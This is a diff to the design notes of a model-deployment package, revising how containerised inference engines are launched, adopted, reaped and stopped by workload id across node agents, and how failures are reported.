+the `workload_id` field off an agent row and refuses anything that is not
+`^dw-[0-9a-f]{12}$`.
+
+`autoadopt.ContainerAutoAdopter.scan_once` fans one `GET /agent/workloads` out
+to every roster node through `Drate_infrince/agentclient.AgentClient`. A row is
+a candidate when it is rank 0, `running`, not `ephemeral`, and its workload id
+is not in `DeploymentManager.handles()` -- a set lookup, so a port two nodes
+both allocated can no longer alias one node's orphan to the other's record,
+which the old port-based dedup did live. The command comes from
+`GET /agent/workloads/{id}/command?rank=0` (what docker holds for the
+container, since the engine is PID 1 -- no ancestor walk), `parse_serve_command`
+turns it back into a shape, and the identity probe (`health.probe` with
+`expect_model`) must answer before `manager.adopt(..., workload_id=)` runs.
+Every rank parses to the same shape: the multi-node block (`--nnodes`,
+`--node-rank`, `--master-*`, `--headless`, `--dist-init-addr`, the
+`--data-parallel-*` four) is read past by name. A workload is adopted on the
+node its head runs on; nothing on a command line says which other nodes it
+spans, so the reconstructed plan does not guess.
+
+`reap.read_containers` reads the same tables (one `ContainerFacts` per workload,
+keyed on its head rank, carrying every node that holds a rank of it) and
+`classify` keeps its veto order: not the launcher's label, ephemeral, exited
+(kept under a live record, whose post-mortem removes it, and kept inside the
+readiness window, because FAILED is written before the exit code is read;
+reapable otherwise, because nothing else ever would -- the agent's
+`workloads/<id>/r0.log` keeps the log), a live record, inside the readiness
+window, an unrecognised command,
+and last the identity probe -- a backend that answers as itself is never
+reaped, with or without a record. `stop_container` is `Launcher.stop(workload_id, hosts=...)`.
+The stranded-`tail -f` sweep is gone with the log followers that caused it:
+the launcher's logs live under `data_dir()/workloads/<id>/` on the node and
+nothing follows them inside the container. `python3 -m backend.models.deploy.reap`
+builds its client from the coordinator's own roster in `--data-dir`.
+
+The gateway's `gpu_procs.attribute` and the manager's `_kill_through_agents`
+use the same label first: `/agent/processes` rows carry `workload_id` (the
+agent joins `containers.workload_ids_for` onto nvidia-smi's list), and
+`core/procmatch.matches_deployment(..., container_workload_id=)` matches on it
+before falling back to the command line and the port. A `sparkrun_*`-named
+container from before the cutover is in no agent's table and is therefore
+neither adopted nor reaped; `legacy.sparkrun_cutover_error` tells the operator
+what to `docker rm -f`.
+
 ## `events.py`
 
 `EventBus` fans out to any number of async subscribers. `subscribe()` is an
@@ -570,15 +508,15 @@ later and less legibly inside the KV cache allocator.
 The import path, and the reason `backend.models.deploy` is imported lazily
 everywhere. `from backend.models.deploy import DeploymentManager,
 StubDeploymentManager` -- both satisfy `DeploymentPort` plus `reconcile()`,
-`render_command()` and `events()`, so swapping one for the other changes nothing
-downstream. `__all__` is 32 names and nothing downstream reaches into a submodule for any
+`preview_launch()` and `events()`, so swapping one for the other changes nothing
+downstream. `__all__` is 24 names and nothing downstream reaches into a submodule for any
 of them: the eleven event constants plus `MEMORY_WARN_FRACTION` and
-`MEMORY_CRITICAL_FRACTION`; `LEGAL`, `SERVING` and `TERMINAL`; the five
-exceptions (`IllegalTransition`, `LaunchError`, `LaunchRefused`,
-`DuplicateDeployment`, `SparkrunNotInstalled`); the types a caller constructs or
-annotates against (`SparkrunAdapter`, `DeploymentStore`, `EventBus`,
-`RecipeSpec`, `LaunchResult`); and four functions -- `probe`, `synthesize`,
-`backend_origin`, `default_served_name`.
+`MEMORY_CRITICAL_FRACTION`; `LEGAL`, `SERVING` and `TERMINAL`; the three
+exceptions (`IllegalTransition`, `LaunchRefused`, `DuplicateDeployment`); the
+types a caller constructs or annotates against (`DeploymentStore`, `EventBus`);
+and `probe`. `LaunchError`, `LaunchResult`, `backend_origin` and
+`default_served_name` are the launcher's and are imported from
+`backend.models.Drate_infrince.launcher`.
 
 ## `fsm.py`
 
@@ -610,20 +548,23 @@ nothing, so there is nothing on disk worth reconciling against.
 
 `derate/core/backend/serving/gateway/states.py` spells `TERMINAL` and `SERVING` a second time
 rather than importing `deploy.fsm`, because `from backend.models.deploy import
-fsm` runs the package `__init__` and pulls the manager, the sparkrun adapter and
+fsm` runs the package `__init__` and pulls the manager, the launcher and
 the event bus into a request-handling module to obtain one frozenset.
 `derate/core/backend/contracts/derived.py` names
 `backend.models.deploy.fsm:TERMINAL`, `backend.models.deploy.fsm:SERVING` and
-`backend.models.deploy.flags:SUPPORTED_RUNTIMES` as canonical, and
+`backend.models.Drate_infrince.engines:SUPPORTED` as canonical, and
 `tests/unit/test_single_source.py` fails when the copy stops matching.
 
 - **`derate/core/backend/node.py`** is the composition root and imports lazily inside
   `build_gateway_deps`, so a worker process never pulls the package in. It builds
-  the one real `DeploymentManager` and also takes `flags.RUNTIMES` and
-  `recipes.container_image`, because the composition root is the only thing that
-  knows which images this build launches.
+  the one `EnginePinStore` and `AgentClient`, hands both to the `Launcher` it
+  gives the one real `DeploymentManager` as `adapter=` and to the `PinJobs`
+  behind `/api/engines`, and asks `Drate_infrince.images.image_source` for the
+  image this node would launch (its platform, its pin) to seed the resolver's
+  image probe -- because the composition root is the only thing that knows
+  which images this build launches.
 - **`derate/core/backend/serving/gateway/internal_api.py`** imports
-  `deploy.flags.sharding_refusal` inside the function that needs it, for the same
+  `Drate_infrince.flags.sharding_refusal` inside the function that needs it, for the same
   package-`__init__` reason, and reaches `handles`, `log_tail` and `progress`
   off the manager through three separate `getattr` calls.
 - **`derate/core/backend/serving/gateway/app.py`** calls `deployments.reconcile` as an optional
@@ -650,51 +591,35 @@ except LaunchRefused as exc:
 
 ## Things that look like details and are not
 
-**A dead engine does not kill its container.** A solo launch execs the serve
-command inside a container that sleeps forever, so `sparkrun cluster check-job`
-still says "running" after the engine has exited: the port never answers and the
-launch waits out the whole `READY_TIMEOUT_S` of 1800s. On this box that was a
-launch that died after thirty seconds and was watched for thirty minutes, with
-the reason -- vLLM refusing to start because 49.56 of 121.69 GiB were free
-against a 0.9 target -- sitting in a log file nothing read. `_RUNTIME_FATAL` is
-what catches it, and `_wait_for_ready` checks `record.progress.fatal` on every
-pass. This is also why `READY_CHECK_JOB_EVERY` is 5 rather than 1: the container
-check costs a subprocess and an off-host SSH round trip, some six hundred of them
-across a long launch, to catch a case the runtime's own words already cover every
-pass. What is left for it is the rarer one, the container itself going away. The
-first pass always checks, so a launch into a container that is already gone still
-fails at once.
+**The engine is PID 1 of its container, and its own words are still read
+first.** `CLAUDE.md` ("A dead engine is a dead container") is the home of that
+fact and why; what it means here is that `is_running` answers `False` on the
+poll after a death (`READY_LIVENESS_EVERY` is 1: the check is a dictionary
+read on the agent) while each engine's `Markers.fatal` is still read on every
+pass and still wins, because the runtime's own line names what to change and
+"backend exited during startup" does not.
 
 **The four slow things are not slow in the order you would guess.** Measured on
 a 0.5B launch with image and weights already local: CUDA graph capture 40s+,
-python/vLLM import twice (APIServer, then the EngineCore fork) ~26s, sparkrun prep
-and `docker run` ~19s, cold `torch.compile` 7.5s, and weight load **5.6s**. The
+python/vLLM import twice (APIServer, then the EngineCore fork) ~26s, image check
+and `docker create` a few seconds, cold `torch.compile` 7.5s, and weight load **5.6s**. The
 shard-counting progress bar -- the only real fraction in the whole launch --
 covers the cheapest step. That is why `Loading weights took` is classified as
 `starting` rather than `loading`: it announces that loading *finished*, and the
 engine work after it was the least visible part of the launch.
 
-**`--no-follow` is in the rendered command, and the 5s liveness check is why it
-is survivable.** sparkrun detaches instead of streaming container logs forever,
-but still does a 5s liveness check before exiting, which is how a container that
-dies on startup surfaces as a non-zero return code.
+**Expert and data parallel are sent only when above 1.** `engines/render.py`
+appends `expert_parallel_arg` only for `plan.expert_parallel > 1` and the
+`--data-parallel-*` block only for `dp > 1`, so a single-replica plan's argv
+has no parallelism flag it did not ask for and the pin-time flag check holds an
+image only to flags a launch can emit.
 
-**Expert and data parallel are sent only when above 1.** sparkrun hashes
-non-default parallelism into the `cluster_id`, so an explicit `1` would change
-the handle -- the thing every stop, log read and liveness check is addressed
-by -- for no reason.
-
-**`gpu_memory_utilization` is read from the argument, not from `self`.**
-`render_command` uses the same value the recipe was synthesized with, because the
-knob is emitted as a CLI override that wins over the recipe default; reading
-`self.gpu_memory_utilization` there would put one number on screen and run
-another. The flag itself is spelled in `flags.py` and nowhere else, and there is a
-test.
-
-**The recipe path is a hash of the recipe's content.** `synthesize()` is pure and
-deterministic, so identical inputs give identical bytes at an identical path.
-That is what makes `render_command()` safe to show a person before they commit to
-the launch it describes.
+**The preview is the launch, rendered.** `preview_launch` goes through the same
+`_refuse` block, the same derived utilization and KV budget, and the same
+`Launcher.preview` renderer as the launch worker, so the argv a person reads
+before committing is the argv rank 0 will run -- the port and the per
+-deployment key are the two things chosen at launch, and the preview says so
+in `notes` and exposes only the env NAMES.
 
 **`RUNTIME_CACHE_DIR` is beside `hub/`, never inside it.**
 `registry/modelcache.py` measures and deletes by walking `hub/models--*`, so a
@@ -703,22 +628,39 @@ weights on the storage screen.
 
 ## Failure behaviour
 
-- **sparkrun is not installed.** `adapter.require()` raises
-  `SparkrunNotInstalled` before anything is created, with the install line and
-  the `DERATE_SPARKRUN_BIN` override in the message. `check_job` returns
-  `{"running": None}` rather than a false negative.
+- **A node cannot start a container.** The agent's `POST /agent/workloads`
+  answers 409 with docker's own last line; the launcher tears down any rank it
+  already started and raises `LaunchError` with that line as `raw`, which
+  `explain_failure` turns into `DOCKER_UNREACHABLE`/`IMAGE_MISSING` when it
+  recognises it. `is_running` answers `None`, never a false negative, for a
+  node that cannot be asked.
 - **The fit gate says `WONT_FIT`.** Nothing starts. `launch_refused` is emitted
   and `LaunchRefused` carries the reason unedited.
 - **The runtime OOMs after passing the gate.** `is_oom()` tags it, a `fit_miss`
   event carries the whole predicted breakdown beside the actual error, and the
   manager logs the predicted-vs-usable byte counts at `error`.
-- **`sparkrun stop` does not confirm.** Escalate to the node agents, then land in
-  `STOPPED` regardless -- with `last_error` naming the cluster id, the hosts and
-  the `sparkrun cluster check-job` command to run, and a `stop_escalated` event.
+- **The node agents do not confirm the stop.** Escalate to a process kill
+  through the agents, then land in `STOPPED` regardless -- with `last_error`
+  naming the workload id, the hosts and the `docker ps --filter
+  label=io.derate.workload=<id>` to run, and a `stop_escalated` event.
   A stop that killed rather than exited gracefully still says so, because that is
   where a half-written cache comes from.
+- **An operator stops a deployment that is still LAUNCHING.** There is no
+  LAUNCHING -> STOPPING edge, so the record lands in FAILED -- with
+  `events.STOP_DURING_LAUNCH_ERROR` as `last_error` and
+  `events.OPERATOR_STOP_REASON` as the transition's reason, whichever path
+  noticed the death first: `stop()` sets `_Record.stop_requested` under the
+  lock before it asks the launcher, and `_fail_launch` reads it, so the
+  SIGTERM traceback the engine prints (a fatal marker) does not turn the
+  operator's request into a crash the restart policy would relaunch.
 - **A node is missing from the registry during the watch.** Skipped, not flapped
   on: a node not yet enrolled must not degrade a healthy deployment at startup.
+- **A node is removed from the roster while a record still references it.**
+  The record stays where it was (LAUNCHING, with the `could not confirm
+  liveness` sentence) by the unknown-is-not-dead rule: nobody can be asked,
+  so nothing is known. A `DELETE` of such a record returns after the 30 s
+  stop budget (`STOP_CONFIRM_TIMEOUT_S`) with `last_error` naming what may be
+  left and where.
 - **A backend probe hangs.** The per-path timeout is derived every tick from
   `DEATH_BOUND_S`, floored at `MIN_PROBE_TIMEOUT_S`, and each probe thread has a
   hard join deadline. A thread still stuck is a daemon and cannot block process
@@ -744,10 +686,6 @@ the labelling question is smaller than the orphaned workload.
 stop admitting and nothing more. Shedding load is recoverable; killing a loaded
 120B model is twenty minutes of reload. The one place this package signals a
 process is `_kill_through_agents`, reached only from an explicit operator stop.
-
-**A parser for sparkrun's VRAM estimation block.** It is advisory, it does not
-block, and its utilization figures are known to be wrong. `sparkrun.py` never
-reads it.
 
 **SGLang launch markers.** They are absent rather than guessed, because that
 container is not on the box `progress.py` was written against. The cost is one
